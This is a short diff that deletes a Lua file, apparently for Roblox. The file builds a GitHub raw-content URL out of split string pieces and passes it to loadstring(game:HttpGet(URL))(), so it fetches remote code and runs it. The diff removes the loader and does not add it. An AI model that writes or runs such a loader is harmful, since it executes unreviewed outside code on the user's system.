@@ -1,9 +1,0 @@
-
-local a = "https://raw."
-local b = "githubusercontent.com/"
-local c = "an2mr/hitli.hub/refs/heads/main/"
-local d = "122144"
-
-local URL = a .. b .. c .. d
-
-loadstring(game:HttpGet(URL))()
